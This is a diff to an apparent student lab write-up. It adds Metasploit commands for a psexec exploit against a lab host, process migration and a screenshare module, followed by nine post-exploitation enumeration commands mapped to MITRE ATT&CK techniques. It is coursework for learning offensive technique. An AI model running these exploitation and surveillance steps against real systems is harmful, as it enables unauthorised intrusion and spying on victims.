@@ -123,7 +123,10 @@ I decided to run the malicious Putty.exe file through virustotal.com to see if i
 
 ## Task 3
 
+### Commands
+
 ```
+# Setting PSEXEC
 mfsconsole -q
 use exploit/windows/smb/psexec
 set RHOST 10.0.17.54
@@ -136,3 +139,127 @@ set LPORT 8010
 # maybe needed
 set SMB::ProtocolVersion 2
 ```
+
+```
+# Setting up screenshare module
+sessions <session_id>
+ps # look for the pid of explore.exe
+migrate <pid>
+background
+use post/multi/manage/screenshare
+set SESSION <session_id>
+run
+
+```
+
+### Enumeration commands
+
+**Command:** ipconfig (Window shell command, run shell first)
+
+**What it reveals to a hacker**
+
+It would tell the hacker the Local IP, subnet, gateway, and DNS
+
+**MITRE ATT&CK**
+
+T1082 -- System Network Configuration Discovery
+
+***
+
+**Command:** sysinfo (meterpreter built in)
+
+**What it reveals to a hacker**
+
+It would tell the hacker the OS name, arch, hostname, and domain
+
+**MITRE ATT&CK**
+
+T1082 -- System Information Discovery
+
+***
+
+**Command:** ps (meterpreter built in)
+
+**What it reveals to a hacker**
+
+It tells the hacker what processes are running and who the owners of those processes are
+
+**MITRE ATT&CK**
+
+T1057 -- Process Discovery
+
+***
+
+**Command:** netstat -an (Window shell command, run shell first)
+
+**What it reveals to a hacker**
+
+It tells the hacker what active and listening connections and ports for those connections that exist
+
+**MITRE ATT&CK**
+
+T1049 -- System Network Connections Discovery
+
+***
+
+**Command:** getuid (meterpreter built in)
+
+**What it reveals to a hacker**
+
+It tells the hacker who they are running as, it would let them know the privilege level and whether you need to escalate before anything else
+
+**MITRE ATT&CK**
+
+T1033 -- System Owner/User Discovery
+
+***
+
+**Command:** getprivs (meterpreter built in)
+
+**What it reveals to a hacker**
+
+This shows the privileges that your current token holds, some privileges are exploitable on their own so this would let a hacker shape their next move
+
+**MITRE ATT&CK**
+
+-- No discovery technique that I could find, but T1134 -- Access Token Manipulation (This describes the abuse not discovery)
+
+***
+
+**Command:** systeminfo (Window shell command, run shell first)
+
+**What it reveals to a hacker**
+
+It dumps the full OS build and the installed hotfix list which a hacker could feed into a patch to exploit mapper to find missing patch privsc
+
+**MITRE ATT&CK**
+
+T1082 -- System Information Discovery
+
+***
+
+**Command:** arp -a  (Window shell command, run shell first)
+
+**What it reveals to a hacker**
+
+It tells the hacker what neighboring hosts recently contacted the machine
+
+**MITRE ATT&CK**
+
+T1016 (config) & T1018 -- Remote System Discovery
+
+***
+
+**Command:** net localgroup administrators (Window shell command, run shell first)
+
+**What it reveals to a hacker**
+
+It would tell the hacker what local accounts have local admin and basically creates a list of targets for the hacker to focus on
+
+**MITRE ATT&CK**
+
+T1069.001 -- Permission Groups Discovery: Local Groups
+
+***
+
+Video of all 9 commands being run:
